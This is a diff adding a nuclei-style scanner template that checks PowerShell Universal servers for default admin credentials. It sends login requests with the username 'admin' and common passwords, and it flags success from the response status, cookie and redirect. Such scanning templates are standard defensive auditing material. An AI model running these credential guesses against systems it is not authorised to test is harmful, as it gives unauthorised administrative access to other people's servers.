@@ -1,0 +1,51 @@
+id: powershell-default-login
+name: PowerShell Universal - Default Login
+author: ap3r
+severity: high
+description: PowerShell Universal default admin credentials were discovered.
+tags:
+- default-login
+- powershell-universal
+- vuln
+- nuclei
+references:
+- https://ironmansoftware.com/powershell-universal
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /api/v1/signin HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/json
+
+
+    {"username":"{{username}}","password":"{{password}}"}'
+  attack: clusterbomb
+  payloads:
+    username:
+    - admin
+    password:
+    - admin
+    - password
+    - powershell
+  redirects: true
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: header
+    words:
+    - Set-Cookie
+    case-insensitive: true
+  - type: word
+    words:
+    - '{"returnUrl":"/admin"}'
+  - type: word
+    negative: true
+    words:
+    - '{"errorMessage":"Bad username or password"}'
